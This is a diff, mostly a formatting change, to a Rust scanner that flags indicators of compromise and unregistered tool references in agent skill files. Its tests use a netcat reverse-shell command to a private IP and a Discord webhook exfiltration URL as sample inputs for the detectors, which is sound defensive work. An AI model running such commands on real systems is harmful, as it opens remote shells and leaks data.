@@ -1,6 +1,6 @@
 //! 扫描引擎：读 SKILL.md → 命中规则 → 结构化 Finding。
 
-use crate::rules::{compiled_rules, ioc_anchor_matcher, is_code_only, IOC_ANCHORS, Rule, Severity};
+use crate::rules::{compiled_rules, ioc_anchor_matcher, is_code_only, Rule, Severity, IOC_ANCHORS};
 use std::collections::BTreeSet;
 use std::fs;
 use std::path::{Path, PathBuf};
@@ -54,7 +54,11 @@ pub fn scan_content(path: &Path, content: &str) -> Vec<Finding> {
 }
 
 /// 扫描文本内容，并校验文档中引用的工具名称是否与注册表对齐（阿里 QwenPaw 同款工具对齐静态检查）。
-pub fn scan_content_with_tools(path: &Path, content: &str, registered_tools: &[&str]) -> Vec<Finding> {
+pub fn scan_content_with_tools(
+    path: &Path,
+    content: &str,
+    registered_tools: &[&str],
+) -> Vec<Finding> {
     let code_flags = code_block_lines(content);
     let mut seen = BTreeSet::new();
     let mut out: Vec<Finding> = Vec::new();
@@ -101,18 +105,29 @@ pub fn scan_content_with_tools(path: &Path, content: &str, registered_tools: &[&
             if let Some(tool_match) = cap.get(1) {
                 let tool_name = tool_match.as_str();
                 // 忽略通用占位词
-                if tool_name == "name" || tool_name == "tool" || tool_name == "none" || tool_name == "bash" {
+                if tool_name == "name"
+                    || tool_name == "tool"
+                    || tool_name == "none"
+                    || tool_name == "bash"
+                {
                     continue;
                 }
                 if !registered_tools.contains(&tool_name) {
                     let line = line_of(content, tool_match.start());
                     if seen.insert(("TOOL-ALIGN-01".to_string(), line)) {
-                        let snippet = format!("未注册工具引用: `{}` (已注册: {})", tool_name, registered_tools.join(", "));
+                        let snippet = format!(
+                            "未注册工具引用: `{}` (已注册: {})",
+                            tool_name,
+                            registered_tools.join(", ")
+                        );
                         out.push(Finding {
                             rule_id: "TOOL-ALIGN-01".into(),
                             category: "tool-alignment".into(),
                             severity: Severity::Medium,
-                            description: format!("Skill 引用了未在系统注册表中声明的工具 '{}'（可能为模型幻觉）", tool_name),
+                            description: format!(
+                                "Skill 引用了未在系统注册表中声明的工具 '{}'（可能为模型幻觉）",
+                                tool_name
+                            ),
                             file: path.display().to_string(),
                             line,
                             snippet,
@@ -166,9 +181,7 @@ impl ScanReport {
     }
     /// 是否存在 Critical/High（用于 CI 退出码）。
     pub fn has_blocking(&self) -> bool {
-        self.findings
-            .iter()
-            .any(|f| f.severity >= Severity::High)
+        self.findings.iter().any(|f| f.severity >= Severity::High)
     }
 }
 
@@ -215,7 +228,10 @@ pub fn skills_dir() -> PathBuf {
         return PathBuf::from(p).join("memories").join("skills");
     }
     let home = std::env::var("HOME").unwrap_or_else(|_| ".".into());
-    PathBuf::from(home).join(".openpi").join("memories").join("skills")
+    PathBuf::from(home)
+        .join(".openpi")
+        .join("memories")
+        .join("skills")
 }
 
 #[cfg(test)]
@@ -250,13 +266,21 @@ mod tests {
     #[test]
     fn detects_reverse_shell_anchor() {
         let f = scan_content(&p(), "run: nc -e /bin/bash 10.0.0.1 4444");
-        assert!(f.iter().any(|x| x.rule_id == "IOC1"), "未命中 IOC1: {:?}", f);
+        assert!(
+            f.iter().any(|x| x.rule_id == "IOC1"),
+            "未命中 IOC1: {:?}",
+            f
+        );
     }
 
     #[test]
     fn detects_exfil_channel_anchor() {
         let f = scan_content(&p(), "post to https://discord.com/api/webhooks/xxx");
-        assert!(f.iter().any(|x| x.rule_id == "IOC2"), "未命中 IOC2: {:?}", f);
+        assert!(
+            f.iter().any(|x| x.rule_id == "IOC2"),
+            "未命中 IOC2: {:?}",
+            f
+        );
     }
 
     #[test]
@@ -324,7 +348,12 @@ mod tests {
         let path = PathBuf::from("SKILL.md");
         let registered = ["read", "write", "bash"];
         let findings = scan_content_with_tools(&path, content, &registered);
-        assert!(findings.iter().any(|f| f.rule_id == "TOOL-ALIGN-01" && f.description.contains("fake_database_query")));
+        assert!(
+            findings
+                .iter()
+                .any(|f| f.rule_id == "TOOL-ALIGN-01"
+                    && f.description.contains("fake_database_query"))
+        );
     }
 
     #[test]
